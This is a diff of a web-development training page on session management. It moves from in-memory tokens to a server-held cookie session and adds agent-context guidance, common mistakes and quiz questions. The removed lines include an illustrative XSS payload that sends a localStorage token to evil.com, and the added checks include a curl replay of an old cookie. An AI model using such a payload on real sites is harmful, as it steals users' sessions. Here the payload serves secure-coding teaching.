-    window.addEventListener('beforeunload', handleBeforeUnload);
-
-    const dispose = () => {
-      window.removeEventListener('beforeunload', handleBeforeUnload);
-      clearTimeout(saveTimeout);
-    };
-
-    return { schedule, flush, dispose };
-  }
-}
-
-export const statePersistence = new StatePersistence();
-
-
-// ===== Usage example =====
-// React app with session and state persistence
-
-import { useEffect, useRef, useState } from 'react';
-
-function App() {
-  const [userPreferences, setUserPreferences] = useState({
-    theme: 'light',
-    language: 'en',
-    notifications: true
-  });
-
-  // Hold the latest preferences in a ref so the auto-save closure
-  // always reads fresh state without re-running the effect.
-  const preferencesRef = useRef(userPreferences);
-  preferencesRef.current = userPreferences;
-
-  // Mount-only effect: restore state and wire up auto-save exactly once.
-  // The `beforeunload` listener is registered inside setupAutoSave and
-  // removed by the returned `dispose` on unmount.
-  const autoSaveRef = useRef(null);
-  useEffect(() => {
-    const restored = statePersistence.restoreState();
-    if (restored?.userPreferences) {
-      setUserPreferences(restored.userPreferences);
-    }
-
-    autoSaveRef.current = statePersistence.setupAutoSave(
-      () => ({ userPreferences: preferencesRef.current })
-    );
-
-    return () => {
-      autoSaveRef.current?.flush();
-      autoSaveRef.current?.dispose();
-    };
-  }, []);
-
-  // Schedule a debounced save whenever preferences actually change.
-  useEffect(() => {
-    autoSaveRef.current?.schedule();
-  }, [userPreferences]);
-  
-  // Listen for timeout warnings
-  useEffect(() => {
-    const handleWarning = (event) => {
-      const minutes = Math.floor(event.detail.remainingTime / 60000);
-      alert(`Your session will expire in ${minutes} minutes. Click to stay logged in.`);
-      
-      // Update activity to extend session
-      sessionManager.lastActivity = Date.now();
-      sessionManager.persistActivity();
-    };
-    
-    window.addEventListener('session-timeout-warning', handleWarning);
-    return () => window.removeEventListener('session-timeout-warning', handleWarning);
-  }, []);
-  
-  return (
-    <div className={`app theme-${userPreferences.theme}`}>
-      {/* App content */}
-    </div>
-  );
+export function renewToken() {
+  refreshing ??= navigator.locks // one per browser
+    .request("refresh-token", refresh)
+    .finally(() => { refreshing = null; }); // one per tab
+  return refreshing;
 }
 ```
+
+The shared promise is the usual fix, and it covers one tab. In a test for this page, two tabs renewed at the same moment. Without the lock, the server saw the old token twice and ended the session. With it, both tabs got a token.
+
+## Context Engineering
+
+The flags, the deadlines and the record are invisible from a front-end repository. Bring those facts in, and keep every real session out.
+
+### What the agent needs to see
+
+| Context | Why it earns its place |
+| --- | --- |
+| The `Set-Cookie` line of the login response, value removed | Proves that the browser already keeps the id |
+| `src/utils/api.js` | The one place that handles a 401 |
+| `vite.config.js` | Shows whether app and API share an origin in development |
+| `src/state/todo/` | The pattern for `src/state/session/` |
+| [`server-session`](/skills/server-session/SKILL.md) skill | Flags, deadlines and the order of a logout |
+
+**Leave out** anything that is itself a session: a live cookie or token, the signing secret in `.env`, a saved Playwright login. The common leak is "Copy as cURL" in Chrome DevTools, which includes the cookie. Whoever reads that transcript can act as you until the session ends. Paste the method, the path, the status and the header names instead. If the agent has to use a signed-in page, give it a test account.
+
+### A rule worth writing down
+
+```markdown
+## Session
+- The server owns the session. The browser holds one opaque id in a cookie:
+  __Host-sid; Path=/; Secure; HttpOnly; SameSite=Lax.
+- No token or session id in localStorage, sessionStorage, the store, a URL or a log.
+- Only src/utils/api.js handles a 401. No component or container reads a cookie.
+- state/session holds a status (unknown, signedIn, signedOut) and the user's id and name.
+- Login creates a new id. Logout deletes the record, then clears the cookie.
+- Deadlines are checked on the server: 30 minutes idle, 12 hours in total.
+- POST, PUT, PATCH and DELETE are refused unless Sec-Fetch-Site is same-origin.
+- Every response that depends on the session sends Cache-Control: no-store.
+```
+
+### How to check the result
+
+- **Storage.** List every place that could keep or send an id:
+
+  ```bash
+  grep -rnE "(local|session)Storage|document\.cookie|Authorization" src \
+    --include='*.js' --include='*.jsx' --exclude='*.test.*'
+  ```
+
+  In `chota-react-saga` this prints four lines, all in `src/utils/api.js` and all about the `todo` key. A login must not add a fifth.
+- **Replay.** Copy the cookie, log out, and send the old value to `/api/todos` with `curl -i --cookie "__Host-sid=<value>"`. It should return data before logout. Only a 401 afterwards proves that logout happened on the server.
+- **Deadlines.** Ask for two server tests: one moves `lastSeen` back 31 minutes, the other moves `startedAt` back 13 hours. Both expect a 401.
+- **Forgery.** Send a `POST` with a valid cookie and `Sec-Fetch-Site: same-site`. It must be refused.
 
 ## Common Mistakes
 
-### 1. Storing Tokens in localStorage
-**Mistake:** Saving access/refresh tokens in localStorage exposes them to XSS attacks.
+### 1. Keeping the token so that it survives a reload
+**Mistake:** Storing the proof of identity where every script on the page can read it.
 
-```javascript
-// ❌ BAD: Token in localStorage vulnerable to XSS
-localStorage.setItem('accessToken', token);
-localStorage.setItem('refreshToken', refreshToken);
-
-// Attacker injects: <script>
-//   fetch('https://evil.com/steal?token=' + localStorage.getItem('accessToken'))
-// </script>
+```js
+// ❌ BAD: one compromised dependency can send this anywhere
+const { token } = await response.json();
+localStorage.setItem("token", token);
 ```
 
-```javascript
-// ✅ GOOD: Tokens in memory + HTTP-only cookies
-class AuthService {
-  constructor() {
-    this.accessToken = null; // Memory only
-    // Refresh token in HTTP-only cookie (set by server)
-  }
-  
-  async login(email, password) {
-    const response = await fetch('/api/auth/login', {
-      method: 'POST',
-      credentials: 'include', // Send/receive cookies
-      body: JSON.stringify({ email, password })
-    });
-    
-    const { accessToken } = await response.json();
-    this.accessToken = accessToken; // Memory only
-    
-    // Server sets: 
-    // res.cookie('refreshToken', token, { httpOnly: true, secure: true })
-  }
-}
+```js
+// ✅ GOOD: the login response sets the cookie, so there is nothing to keep
+const response = await fetchApi("/session", { method: "POST", body: credentials });
+const user = await response.json(); // { id, name }
 ```
 
-**Why it matters:** XSS attacks can read localStorage but not HTTP-only cookies. Access token in memory cleared on page refresh (refresh from cookie).
+**Why it matters:** A stolen token works from the attacker's own machine until it expires. `sessionStorage` is no safer, and encrypting the token does not help when the key is on the same page. The exception is a site with no server to set a cookie. This training site is static, so if you sign in here, your tokens are in `localStorage`. Access tokens are short-lived and checked on every page load, but the stored refresh token can fetch more.
 
-### 2. Not Handling Token Refresh Race Conditions
-**Mistake:** Multiple simultaneous API calls trigger multiple refresh requests.
+### 2. Two values for three states
+**Mistake:** Starting with "not signed in" before anybody has asked the server.
 
-```javascript
-// ❌ BAD: Race condition - multiple refresh calls
-async function apiCall(url) {
-  const token = await getAccessToken();
-  
-  const response = await fetch(url, {
-    headers: { Authorization: `Bearer ${token}` }
-  });
-  
-  if (response.status === 401) {
-    await refreshAccessToken(); // Multiple calls trigger multiple refreshes!
-    return apiCall(url); // Retry
-  }
-  
-  return response;
-}
-
-// If 5 API calls happen simultaneously, all get 401, all trigger refresh
+```jsx
+// ❌ BAD: false means "nobody" and also "not asked yet"
+const isAuthenticated = useSelector((state) => state.session.isAuthenticated);
+if (!isAuthenticated) return <Navigate to="/login" replace />;
 ```
 
-```javascript
-// ✅ GOOD: Single refresh with promise caching
-class AuthService {
-  constructor() {
-    this.accessToken = null;
-    this.refreshPromise = null; // Cache refresh promise
-  }
-  
-  async refreshAccessToken() {
-    // Return existing refresh promise if already refreshing
-    if (this.refreshPromise) {
-      return this.refreshPromise;
-    }
-    
-    this.refreshPromise = fetch('/api/auth/refresh', {
-      method: 'POST',
-      credentials: 'include'
-    })
-      .then(r => r.json())
-      .then(data => {
-        this.accessToken = data.accessToken;
-        this.refreshPromise = null; // Clear promise
-        return data.accessToken;
-      })
-      .catch(error => {
-        this.refreshPromise = null;
-        throw error;
-      });
-    
-    return this.refreshPromise;
-  }
-}
-
-// Now multiple simultaneous 401s share single refresh request
+```jsx
+// ✅ GOOD: nobody is sent away before the answer is in
+const status = useSelector((state) => state.session.status);
+if (status === "unknown") return <Skeleton />;
+if (status === "signedOut") return <Navigate to="/login" replace />;
 ```
 
-**Why it matters:** Multiple refresh requests can cause token rotation issues and server rate limiting.
+**Why it matters:** The first render always comes before the answer. The bad version sends signed-in users to the login page on every reload. The usual repair is a copy of the user in `localStorage`, which is stale as soon as the session ends. Draw a [skeleton](../ui/skeleton.html) meanwhile. With SSR the server has the cookie, so it can answer before the first paint.
 
-### 3. Not Synchronizing Logout Across Tabs
-**Mistake:** User logs out in one tab but remains logged in on others.
+### 3. A logout that only forgets
+**Mistake:** Clearing what the browser knows and leaving the record alive.
 
-```javascript
-// ❌ BAD: Logout only affects current tab
-async function logout() {
-  authService.accessToken = null;
-  await fetch('/api/auth/logout', { credentials: 'include' });
-  window.location.href = '/login';
-}
-
-// Other tabs still have accessToken in memory, causing confusing 401 errors
+```js
+// ❌ BAD: the cookie and the record still work
+const logout = () => {
+  dispatch(signedOut());
+  navigate("/login");
+};
 ```
 
-```javascript
-// ✅ GOOD: Broadcast logout to all tabs
-class SessionSync {
-  constructor() {
-    this.channel = new BroadcastChannel('auth-channel');
-    this.setupListeners();
-  }
-  
-  setupListeners() {
-    this.channel.addEventListener('message', (event) => {
-      if (event.data.type === 'LOGOUT') {
-        // Another tab logged out - logout this tab too
-        authService.accessToken = null;
-        window.location.href = '/login';
-      }
-    });
-    
-    // Fallback for browsers without BroadcastChannel
-    window.addEventListener('storage', (event) => {
-      if (event.key === 'logout-event') {
-        authService.accessToken = null;
-        window.location.href = '/login';
-      }
-    });
-  }
-  
-  broadcastLogout() {
-    // Broadcast to other tabs
-    this.channel.postMessage({ type: 'LOGOUT' });
-    
-    // localStorage fallback (triggers storage event in other tabs)
-    localStorage.setItem('logout-event', Date.now().toString());
-    localStorage.removeItem('logout-event');
-  }
-}
+```js
+// ✅ GOOD: the server first, then the other tabs, then this one
+const tabs = new BroadcastChannel("session");
+tabs.onmessage = () => window.location.assign("/login");
 
-async function logout() {
-  sessionSync.broadcastLogout(); // Notify all tabs
-  authService.accessToken = null;
-  await fetch('/api/auth/logout', { credentials: 'include' });
-  window.location.href = '/login';
-}
+const logout = async () => {
+  await fetchApi("/session", { method: "DELETE" }); // 204, even if the session had ended
+  tabs.postMessage("ended");
+  window.location.assign("/login");
+};
 ```
 
-**Why it matters:** Inconsistent authentication state across tabs confuses users and causes unexpected 401 errors.
+**Why it matters:** If the request fails, the user is still signed in, and the screen should say so. The full page load matters too, because a client-side route change leaves the last user's todos in the store for the next one. On the server, clear the cookie with the attributes it was set with. In our test, Chromium 159 ignored a deletion of `__Host-sid` that lacked `Secure`, and the user stayed signed in.
 
-### 4. Logging Out Only Client-Side
-**Mistake:** Clearing the in-memory token (and maybe redirecting) without telling the server to revoke the refresh token.
+### 4. A personal answer that a cache may keep
+**Mistake:** Returning one user's data without saying that it belongs to one user.
 
-```javascript
-// BAD: client-side-only logout
-function logout() {
-  authService.accessToken = null;
-  // Refresh token cookie still valid on the server!
-  // Anyone replaying it (stolen laptop, shared computer, leaked log)
-  // can mint fresh access tokens until it naturally expires.
-  window.location.href = '/login';
-}
+```js
+// ❌ BAD: to a CDN this looks like any other JSON
+return Response.json(await todosOf(session.userId));
 ```
 
-```javascript
-// GOOD: revoke server-side, then clear locally
-async function logout() {
-  try {
-    // Server deletes the refresh token from its store and clears the cookie.
-    await fetch('/api/auth/logout', {
-      method: 'POST',
-      credentials: 'include'
-    });
-  } finally {
-    // Always clear client state, even if the server call fails,
-    // so the UI doesn't get stuck in a half-logged-in state.
-    authService.accessToken = null;
-    sessionSync.broadcastLogout();
-    window.location.href = '/login';
-  }
-}
-
-// Server side (Express): actually invalidate the token.
-app.post('/api/auth/logout', (req, res) => {
-  const refreshToken = req.cookies.refreshToken;
-  refreshTokens.delete(refreshToken);   // remove from store / DB
-  res.clearCookie('refreshToken');
-  res.json({ ok: true });
+```js
+// ✅ GOOD: nobody keeps a copy
+return Response.json(await todosOf(session.userId), {
+  headers: { "Cache-Control": "no-store" },
 });
 ```
 
-**Why it matters:** A logout that only forgets the access token in the current tab leaves the long-lived refresh token alive. Anyone with access to the cookie (shared machine, browser sync to another device, exfiltrated session) can keep minting access tokens until rotation or absolute expiry. Real logout means the server stops accepting that refresh token immediately.
+**Why it matters:** By default, a shared cache must not reuse the response to a request that carried an `Authorization` header. A cookie gives no such protection, and neither does `Set-Cookie` on the response. So a CDN rule that was harmless with tokens can hand one user's list to the next. The same goes for a page rendered with the user's name in it. See [SSR](ssr.html).
 
 ## Quick Quiz
 
 {% include quiz.html id="session-1"
-   question="What's the purpose of having both an access token AND a refresh token?"
-   options="A|It's just historical;;B|Refresh tokens are deprecated;;C|Short-lived access tokens limit the damage if one leaks; a longer-lived refresh token (stored more securely, usually in an httpOnly cookie) lets the client exchange for new access tokens without asking the user to re-log in. Separation of duties;;D|They are the same token"
-   correct="C"
-   explanation="Compromise an access token and the window of misuse is minutes. Compromise the refresh token and you need a different, harder attack (XSS can't read httpOnly cookies) — defence in depth." %}
+   question="Your app and your API share one domain. Support must be able to sign out a stolen laptop at once. What does the browser hold?"
+   options="A|A signed token with the user's id and role, valid for 12 hours;;B|A random id in a cookie, with the record on the server;;C|An access token in memory and a refresh token in a cookie"
+   correct="B"
+   explanation="Delete the record and the next request is refused. A signed token stays valid until it expires, and an access token until the next refresh. With one domain and one API, you gain nothing in return." %}
 
 {% include quiz.html id="session-2"
-   question="How does token rotation prevent replay attacks?"
-   options="A|It disables token expiry;;B|By making tokens longer;;C|Every refresh exchanges the current refresh token for a new one and invalidates the old one. If an attacker replays an old refresh token, the server detects the collision and can revoke the whole family — confining the compromise and forcing a genuine re-auth;;D|Rotation is purely cosmetic"
+   question="Since the last change, each reload sends signed-in users to <code>/login</code>. The cookie is valid. What do you ask for?"
+   options="A|A longer <code>Max-Age</code>, so that the cookie survives the reload;;B|A copy of the user in <code>localStorage</code>, read before the first render;;C|A third state for “not answered yet”;;D|<code>SameSite=None</code> on the cookie"
    correct="C"
-   explanation="Rotation + detection of reused refresh tokens is the OAuth 2.1 recommendation. It turns a silent replay into a visible anomaly the server can respond to." %}
+   explanation="The guard runs before the server has said who this is, and it reads the starting value as an answer. A copy in localStorage hides the redirect, and it is wrong as soon as the session has ended on the server." %}
 
 {% include quiz.html id="session-3"
-   question="What's a clean way to implement cross-tab session sync (so logging out in one tab logs out in all)?"
-   options="A|Poll localStorage every 500ms;;B|Only open one tab;;C|Use BroadcastChannel or the 'storage' event to notify other tabs of login/logout/refresh events, and have each tab react (clear state, redirect to /login, retry requests with the new token);;D|Reload every tab on any click"
-   correct="C"
-   explanation="BroadcastChannel is the modern API; the 'storage' event is a fallback for older browsers. Either way: one tab publishes session events, all tabs subscribe." %}
+   question="An agent in the front-end repository has to fix the login. What do you paste?"
+   options="A|The method, path, status and <code>Set-Cookie</code> line, with the value removed;;B|&quot;Copy as cURL&quot; of a request that works in your browser;;C|The backend's <code>.env</code> file, so that it can sign its own test sessions"
+   correct="A"
+   explanation="The flags and the status are the facts it lacks. The cURL command contains your live cookie, and the .env file contains the secret behind everybody's." %}
 
 {% include quiz.html id="session-4"
-   question="What's the difference between a sliding and an absolute session timeout?"
-   options="A|Absolute timeout only applies server-side;;B|Sliding timeout extends the expiry on every activity (&quot;idle for 30 minutes&quot; logs you out); absolute timeout expires a session N hours after login regardless of activity — so even an active session periodically forces re-auth. Most systems combine both: sliding for idle, absolute for hard cap;;C|Sliding timeout is insecure;;D|They're identical"
-   correct="B"
-   explanation="Sliding = user-friendly, limits idle risk. Absolute = security-friendly, caps session lifetime even for active users. Combine them for the best of both." %}
+   question="The session cookie on <code>app.example.com</code> has <code>SameSite=Lax</code>. Which request can still change data as the user?"
+   options="A|A form on <code>evil.com</code> that posts to your API;;B|A <code>fetch()</code> with <code>POST</code> from an advert on another site;;C|An image tag on <code>evil.com</code> that points to your API;;D|A form on <code>blog.example.com</code> that posts to your API"
+   correct="D"
+   explanation="Lax compares sites, and every subdomain of example.com is the same site. If somebody can add HTML to the blog, they can post to the app. A check for Sec-Fetch-Site: same-origin refuses it." %}
 
 {% include quiz.html id="session-5"
-   question="How should you persist session state across page reloads?"
-   options="A|Only use cookies for everything;;B|In-memory only, so refresh always logs the user out;;C|Put tokens in the URL;;D|Keep the access token (or session id) in httpOnly cookie for the server to read, or in memory with a refresh cookie that re-hydrates on boot; avoid localStorage for tokens (XSS-readable). Put non-sensitive UI state in sessionStorage"
-   correct="D"
-   explanation="httpOnly cookies for secrets, memory (or ephemeral store) for the access token, and sessionStorage for non-sensitive UI state is the battle-tested combo." %}
+   question="An agent reports that logout is done. Which evidence do you accept?"
+   options="A|The app shows the login page, and Back does not return to the list;;B|The cookie is gone from the Application panel in DevTools;;C|The old cookie value, sent again with curl, gets a 401;;D|<code>document.cookie</code> is empty"
+   correct="C"
+   explanation="The other three describe this browser. A copy of the id somewhere else keeps working until the server deletes the record. document.cookie never showed an HttpOnly cookie in the first place." %}
 
 ## References
 
-- [Auth0 Session Management Best Practices](https://auth0.com/blog/application-session-management-best-practices/)
-- [OWASP Session Management Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Session_Management_Cheat_Sheet.html)
-- [RFC 6749 - OAuth 2.0 Authorization Framework](https://tools.ietf.org/html/rfc6749)
-- [JWT Best Practices](https://tools.ietf.org/html/rfc8725)
-- [BroadcastChannel API](https://developer.mozilla.org/en-US/docs/Web/API/Broadcast_Channel_API)
+- [OAuth 2.0 for Browser-Based Applications](https://datatracker.ietf.org/doc/rfc10017/), RFC 10017, August 2026: cookie rules, token storage, and when you do not need OAuth
+- [Session management](https://developer.mozilla.org/en-US/docs/Web/Security/Authentication/Session_management), MDN, updated February 2026: server records and signed tokens compared
+- [Session Management Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Session_Management_Cheat_Sheet.html), OWASP
+- [Digital Identity Guidelines: Session Management](https://pages.nist.gov/800-63-4/sp800-63b/session/), NIST SP 800-63B-4, 2025
+- [Cross-site request forgery](https://developer.mozilla.org/en-US/docs/Web/Security/Attacks/CSRF), MDN, updated September 2026: `Sec-Fetch-Site` and the alternatives
+- [Web Locks API](https://developer.mozilla.org/en-US/docs/Web/API/Web_Locks_API), MDN
+- [Authentication](authentication.html): what happens before a session starts
+- [Proxy](proxy.html): one origin for the app and its API
